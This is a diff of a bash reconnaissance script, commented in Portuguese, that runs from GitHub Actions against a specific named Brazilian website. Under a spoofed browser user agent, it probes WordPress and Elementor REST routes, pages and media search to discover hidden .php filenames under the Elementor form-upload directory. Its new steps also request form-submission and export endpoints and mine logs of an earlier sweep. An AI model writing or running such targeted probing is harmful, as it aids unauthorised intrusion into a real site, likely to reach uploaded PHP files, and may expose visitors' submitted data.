@@ -1,7 +1,7 @@
 #!/usr/bin/env bash
 # probe-rest.sh — RVG (rotaverdegoias.com.br): procurar ATALHO que revele os
 # nomes de /wp-content/uploads/elementor/forms/<hex13>.php sem varrer 16^5.
-# Roda no GitHub Actions (ubuntu-latest). ~22 requests, UA Chrome/131.
+# Roda no GitHub Actions (ubuntu-latest). ~26 requests, UA Chrome/131.
 # Loguea cada probe como:  == [label] <url> => <http_code> <size>  + corpo[0:300]
 set -u
 BASE="https://rotaverdegoias.com.br"
@@ -57,11 +57,14 @@ say "### forms=$FORMS"
 probe "wpjson-root" "$BASE/wp-json/"
 if jqok '.routes' "$LAST"; then
   jq -r '.routes | keys[]' "$LAST" > "$OUT/routes.all" 2>/dev/null || true
-  grep -iE 'elementor|form|media|upload' "$OUT/routes.match" 2>/dev/null || true
   grep -iE 'elementor|form|media|upload' "$OUT/routes.all" > "$OUT/routes.match" || true
   say "-- namespaces: $(jq -r '(.namespaces // []) | join(", ")' "$LAST" 2>/dev/null)"
   say "-- total rotas: $(wc -l < "$OUT/routes.all" | tr -d ' ')  matches(elementor|form|media|upload): $(wc -l < "$OUT/routes.match" | tr -d ' ')"
   head -40 "$OUT/routes.match" | tee -a "$LOG" || true
+  say "-- rotas contendo 'form' (lista COMPLETA):"
+  grep -i 'form' "$OUT/routes.match" | tee -a "$LOG" || true
+  say "-- refs 'forms/' cru no indice wp-json:"
+  grep -oiE "[^\"' <>]*forms/[^\"' <>]*" "$LAST" 2>/dev/null | sort -u | head -15 | tee -a "$LOG" || true
 else
   say "-- wp-json NAO retornou JSON de rotas (jschallenge/WAF?)"
 fi
@@ -133,20 +136,55 @@ fi
 if [[ -n "$LINK" ]]; then
   probe "page47-rendered" "$LINK" -L
   grep -oiE "[^\"' <>]*forms/[^\"' <>]*\.php" "$LAST" 2>/dev/null | sort -u | head -25 | tee -a "$LOG" || true
-  grep -oiE "[^\"' <>]*\.php[^\"' <>]*" "$LAST" 2>/dev/null | sort -u | head -25 > "$OUT/rendered.forms"
-  say "-- rendered: refs .php unicas=$(wc -l < "$OUT/rendered.forms" 2>/dev/null | tr -d ' ')"
+  grep -oiE "[^\"' <>]*forms/[^\"' <>]*\.php" "$LAST" 2>/dev/null | sort -u | head -25 > "$OUT/rendered.forms"
+  say "-- rendered: refs forms/*.php unicas=$(wc -l < "$OUT/rendered.forms" 2>/dev/null | tr -d ' ')"
 fi
 
 # ---------- fallback rest_route (WAF pode barrar /wp-json/) ----------
 probe "restroute-media" "$BASE/?rest_route=/wp/v2/media&per_page=100&search=.php"
 media_report "restroute-media"
 
+# ---------- 8) rotas /elementor/v1/forms* (reveladas pelo indice round 1) ----------
+probe "el-forms" "$BASE/wp-json/elementor/v1/forms"
+if jqok 'type=="array"' "$LAST"; then
+  say "-- [el-forms] itens=$(jq 'length' "$LAST")"
+  jq -r '.[] | [ (.id // "?"), (.name // .title // .form_name // .post_title // .label // "?") ] | join("\t")' "$LAST" 2>/dev/null > "$OUT/forms.el-forms.tsv" || true
+  head -25 "$OUT/forms.el-forms.tsv" | tee -a "$LOG" || true
+  say "-- [el-forms] item cru [0]:"
+  jq -c '.[0] // empty' "$LAST" 2>/dev/null | head -c 400 | tee -a "$LOG"; echo
+elif jqok '.' "$LAST"; then
+  say "-- [el-forms] resposta NAO-array:"
+  head -c 400 "$LAST" | tee -a "$LOG"; echo
+fi
+probe "el-form-submissions" "$BASE/wp-json/elementor/v1/form-submissions?per_page=100"
+if jqok 'type=="array"' "$LAST"; then
+  say "-- [el-form-submissions] itens=$(jq 'length' "$LAST")"
+  jq -c '.[0] // empty' "$LAST" 2>/dev/null | head -c 400 | tee -a "$LOG"; echo
+fi
+probe "el-form-sub-export" "$BASE/wp-json/elementor/v1/form-submissions/export"
+head -c 300 "$LAST" 2>/dev/null | tr '\n' ' ' | tee -a "$LOG"; echo
+
+# ---------- 9) nomes citados em runs anteriores do rvg-sweep (log via API) ----------
+if [[ -n "${GITHUB_TOKEN:-}" && -n "${GITHUB_REPOSITORY:-}" ]]; then
+  gh(){ curl -s --max-time 20 -H "Authorization: Bearer $GITHUB_TOKEN" -H "Accept: application/vnd.github+json" "$1" 2>/dev/null; }
+  srun="$(gh "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/actions/workflows/rvg-sweep.yml/runs?per_page=3" | jq -r '.workflow_runs[0].id // empty' 2>/dev/null)"
+  if [[ -n "$srun" ]]; then
+    sjid="$(gh "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/actions/runs/$srun/jobs" | jq -r '.jobs[0].id // empty' 2>/dev/null)"
+    if [[ -n "$sjid" ]]; then
+      gh "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/actions/jobs/$sjid/logs" > "$OUT/sweep.log.gh" 2>/dev/null || true
+      grep -oE 'forms/[0-9a-f]{8,16}\.php' "$OUT/sweep.log.gh" 2>/dev/null | sed 's|forms/||' | sort -u | head -30 > "$OUT/sweeplog.forms" || true
+      say "-- log rvg-sweep run#$srun: $(wc -c < "$OUT/sweep.log.gh" 2>/dev/null | tr -d ' ') bytes; nomes forms/*.php citados: $(wc -l < "$OUT/sweeplog.forms" 2>/dev/null | tr -d ' ')"
+      head -20 "$OUT/sweeplog.forms" | tee -a "$LOG" || true
+    fi
+  fi
+fi
+
 # ---------- VEREDITO ----------
 say ""
 say "########## VEREDITO ##########"
 say "-- requests totais: $N"
 FOUND=0
-for f in "$OUT"/forms.*.txt "$OUT"/autoindex*.hrefs "$OUT"/sitemap.forms "$OUT"/rendered.forms; do
+for f in "$OUT"/forms.*.txt "$OUT"/forms.*.tsv "$OUT"/autoindex*.hrefs "$OUT"/sitemap.forms "$OUT"/rendered.forms "$OUT"/sweeplog.forms; do
   [[ -s "$f" ]] || continue
   cnt="$(wc -l < "$f" | tr -d ' ')"
   say "-- FONTE $(basename "$f"): $cnt nome(s)"
@@ -156,7 +194,7 @@ done
 if (( FOUND > 0 )); then
   say "-- VEREDITO: SIM — existe rota que revela nomes de forms/*.php (fontes acima)"
   say "-- nomes uniqid candidatos (todas as fontes, ate 20):"
-  cat "$OUT"/forms.*.txt "$OUT"/autoindex*.hrefs "$OUT"/sitemap.forms "$OUT"/rendered.forms 2>/dev/null \
+  cat "$OUT"/forms.*.txt "$OUT"/forms.*.tsv "$OUT"/autoindex*.hrefs "$OUT"/sitemap.forms "$OUT"/rendered.forms "$OUT"/sweeplog.forms 2>/dev/null \
     | sed 's/.*\///' | grep -oE '[0-9a-f]{6,16}\.php' | sort -u | head -20 | tee -a "$LOG" || true
 else
   say "-- VEREDITO: NAO — nenhuma rota revelou nomes; varredura aleatoria segue o caminho"
